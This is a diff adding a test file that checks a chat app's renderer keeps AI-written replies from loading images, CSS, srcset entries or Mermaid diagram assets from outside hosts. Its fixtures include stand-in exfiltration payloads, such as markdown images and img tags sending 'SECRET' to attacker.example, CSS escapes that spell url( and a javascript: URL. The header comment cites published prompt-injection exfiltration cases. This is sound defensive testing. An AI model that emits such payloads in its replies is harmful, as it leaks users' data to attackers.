@@ -1,0 +1,189 @@
+import {
+  afterAll,
+  afterEach,
+  beforeAll,
+  describe,
+  expect,
+  test,
+} from "bun:test";
+import { GlobalRegistrator } from "@happy-dom/global-registrator";
+import { cleanup, render, waitFor } from "@testing-library/react";
+import { BotMarkdown } from "@/lib/markdown";
+import {
+  cssWithoutOutsideLoads,
+  isOwnAddress,
+  mermaidWithoutOutsideLoads,
+  ownSrcset,
+} from "@/lib/web-resources";
+import { settleReactWork } from "./settle-react-work";
+
+/**
+ * Nothing a Bot wrote loads from another host until the person clicks (lib/web-resources.ts). The
+ * rules here are read against the addresses and CSS that published exfiltration write-ups used:
+ * Rehberger's Claude and Bing Chat images (2023), the Cursor Mermaid report (CVE-2025-54132), and
+ * CSS escapes that spell `url(` without writing it. Then a Bot's reply, through the real renderer:
+ * the picture from another host is Show image with no address to load, and ours draws.
+ *
+ * The real-browser test, every surface and every engine, is web-images-browser.test.tsx.
+ */
+
+const ORIGINS = ["http://localhost"];
+const BASE = "http://localhost/channel/launch";
+const own = (address: string) => isOwnAddress(address, ORIGINS, BASE);
+
+beforeAll(() => {
+  GlobalRegistrator.register({ url: BASE });
+});
+
+afterEach(() => {
+  cleanup();
+});
+
+afterAll(async () => {
+  await settleReactWork();
+  GlobalRegistrator.unregister();
+});
+
+describe("whose address it is", () => {
+  test("another host, protocol-relative, and odd schemes are not ours", () => {
+    for (const address of [
+      "https://wuzzi.net/logo.png?q=SECRET",
+      "http://attacker.example/x",
+      "//attacker.example/x.png",
+      " \thttps://attacker.example/x",
+      "HTTPS://ATTACKER.EXAMPLE/X",
+      "https://localhost.attacker.example/x",
+      "https://localhost:8443/x",
+      "ftp://attacker.example/x",
+      "javascript:alert(1)",
+      "ht\ntps://attacker.example/x",
+    ])
+      expect({ address, own: own(address) }).toEqual({ address, own: false });
+  });
+
+  test("our own origin, relative addresses, data and blob are ours", () => {
+    for (const address of [
+      "/api/v2/organizations/default/attachments/att_1",
+      "api/attachments/att_1",
+      "http://localhost/api/attachments/att_1",
+      "data:image/png;base64,iVBORw0KGgo=",
+      "blob:http://localhost/1b2c",
+      "#gradient",
+    ])
+      expect({ address, own: own(address) }).toEqual({ address, own: true });
+  });
+
+  test("a srcset keeps only our candidates", () => {
+    expect(
+      ownSrcset(
+        "/a.png 1x, https://attacker.example/b.png?d=1 2x, data:image/png;base64,AA== 3x",
+        own,
+      ),
+    ).toBe("/a.png 1x, data:image/png;base64,AA== 3x");
+    expect(
+      ownSrcset("https://attacker.example/a.png 480w, //x.example/b 800w", own),
+    ).toBeUndefined();
+  });
+});
+
+describe("CSS loads nothing from another host", () => {
+  const cases: [string, string][] = [
+    ["background:url(https://attacker.example/p.gif?d=1)", "background:none"],
+    [
+      "background-image: url( 'https://a.example/x' )",
+      "background-image: none",
+    ],
+    ['background:URL("//a.example/x")', "background:none"],
+    ["background:\\75 rl(https://a.example/x)", "background:none"],
+    ["background:u\\72l(https://a.example/x)", "background:none"],
+    [
+      'background-image:image-set("https://a.example/x.png" 1x)',
+      "background-image:none",
+    ],
+    [
+      "background-image:-webkit-image-set(url(https://a.example/x.png) 1x)",
+      "background-image:none",
+    ],
+    ["@import url(https://a.example/x.css); .a{color:red}", " .a{color:red}"],
+    ['@import "https://a.example/x.css";.a{}', ".a{}"],
+    [
+      "@font-face{font-family:x;src:url(https://a.example/f.woff2)}",
+      "@font-face{font-family:x;src:none}",
+    ],
+    ["mask:url(https://a.example/m.svg#m)", "mask:none"],
+  ];
+  for (const [input, output] of cases)
+    test(input, () => {
+      expect(cssWithoutOutsideLoads(input, own)).toBe(output);
+    });
+
+  test("references inside the document and our own addresses stay", () => {
+    for (const css of [
+      "fill:url(#paint0_linear)",
+      "background:url(/api/attachments/a.png)",
+      "background:url(data:image/png;base64,AA==)",
+      "color:rgb(1 2 3);font-family:Inter, sans-serif",
+      "transform:translate(10px, 4px) scale(1.2)",
+    ])
+      expect(cssWithoutOutsideLoads(css, own)).toBe(css);
+  });
+});
+
+describe("a Mermaid diagram's source", () => {
+  test("an image shape and a style's url() are held before Mermaid draws", () => {
+    const source = [
+      "flowchart LR",
+      '  A@{ img: "https://attacker.example/x.png?d=SECRET", label: "Logo", pos: "t", h: 60 }',
+      "  B[Plain]",
+      "  style B fill:\\75 rl(https://attacker.example/b.png)",
+      '  click B "https://docs.example.com/b" "Open the docs"',
+      "  A --> B",
+    ].join("\n");
+    const held = mermaidWithoutOutsideLoads(source, own);
+    expect(held.held).toBe(2);
+    expect(held.source).not.toContain("attacker.example");
+    // A link is followed only on a click, and stays.
+    expect(held.source).toContain('click B "https://docs.example.com/b"');
+  });
+
+  test("a diagram with nothing from another host is unchanged", () => {
+    const source =
+      "flowchart TD\n  A[Start] --> B{Ready?}\n  style A fill:#f9f";
+    expect(mermaidWithoutOutsideLoads(source, own)).toEqual({
+      source,
+      held: 0,
+    });
+  });
+});
+
+test("a reply's picture from another host is Show image, with no address to load", async () => {
+  const view = render(
+    <BotMarkdown>
+      {[
+        "Here is the summary.",
+        "",
+        "![Q3 chart](https://attacker.example/log?q=SECRET)",
+        "",
+        '<img src="https://attacker.example/raw.png?d=1" alt="raw">',
+        "",
+        '<img src="//attacker.example/relative.png?d=1" alt="relative">',
+        "",
+        '<picture><source srcset="https://attacker.example/s.png 1x"><img src="/api/attachments/ours.png" alt="ours"></picture>',
+      ].join("\n")}
+    </BotMarkdown>,
+  );
+  await waitFor(() => {
+    expect(view.getAllByRole("button", { name: "Show image" })).toHaveLength(2);
+  });
+  const addresses = [...view.container.querySelectorAll("img, source")].map(
+    (element) =>
+      element.getAttribute("src") ?? element.getAttribute("srcset") ?? "",
+  );
+  expect(addresses.filter((address) => address.includes("attacker"))).toEqual(
+    [],
+  );
+  expect(view.getByRole("img", { name: "ours" }).getAttribute("src")).toBe(
+    "/api/attachments/ours.png",
+  );
+  expect(view.getByRole("figure", { name: "Q3 chart" })).toBeTruthy();
+});
